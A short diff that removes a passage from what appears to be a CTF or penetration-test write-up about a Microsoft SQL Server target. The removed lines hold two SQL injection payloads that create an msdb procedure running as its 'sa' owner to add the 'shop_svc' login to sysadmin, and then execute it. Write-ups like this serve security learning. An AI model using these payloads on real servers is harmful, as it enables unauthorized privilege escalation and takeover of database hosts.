@@ -283,20 +283,5 @@ Ill then check the roles and get the owner of those databases i am trustworthy o
 
 Both are owned by `sa` which is good news, this means this is a vector to get RCE
 
-![](Pasted%20image%2020261203193409.png)
-
-Since i cannot execute commands directly using `UNION SELECT` ill create a procedure to elevate privs
-
-```python
-' ; EXEC sp_executesql 'CREATE PROCEDURE msdb.dbo.p WITH EXECUTE AS OWNER AS EXEC sp_addsrvrolemember ''shop_svc'',''sysadmin'''; -- -   
-```
-
-![](Pasted%20image%2020261203193547.png)
-
-Ill then execute it
-
-```python
-' ; EXEC msdb.dbo.p; -- -   
-```
 
 
